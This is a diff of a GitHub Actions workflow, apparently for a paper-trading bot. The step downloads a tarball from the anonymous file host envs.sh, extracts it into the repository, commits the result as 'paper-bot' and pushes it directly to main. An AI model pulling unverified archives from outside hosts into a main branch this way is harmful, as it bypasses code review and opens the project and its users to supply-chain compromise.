@@ -16,11 +16,11 @@ jobs:
       - name: Download and apply alerts files
         run: |
           set -e
-          curl -fsSL https://envs.sh/JaRlGGvw.gz -o /tmp/alerts-stage.tar.gz
-          tar -xzf /tmp/alerts-stage.tar.gz -C .
+          curl -fsSL https://envs.sh/4R492dQ4.gz -o /tmp/alerts-code.tar.gz
+          tar --exclude='.github/*' -xzf /tmp/alerts-code.tar.gz -C .
           git config user.name "paper-bot"
           git config user.email "paper-bot@users.noreply.github.com"
-          git add notify.py tools/heartbeat.py tools/daily_summary.py tools/manual_trade.py .github/workflows/heartbeat.yml .github/workflows/daily-summary.yml .github/workflows/bot.yml .github/workflows/manual-trade.yml runner.py docs/app.js docs/style.css docs/index.html docs/ALERTS.md README.md tests/test_notify.py tests/test_dashboard_home.py tests/test_auto_tune.py tests/test_challenge.py tests/test_chart_marks.py tests/test_control_panel.py
+          git add notify.py tools/heartbeat.py tools/daily_summary.py tools/manual_trade.py runner.py docs/app.js docs/style.css docs/index.html docs/ALERTS.md README.md tests/test_notify.py tests/test_dashboard_home.py tests/test_auto_tune.py tests/test_challenge.py tests/test_chart_marks.py tests/test_control_panel.py
           git commit -m "Add webhook alerts, heartbeat and daily summary"
           for i in 1 2 3 4 5 6 7 8; do
             if git push origin HEAD:main; then echo Pushed; exit 0; fi
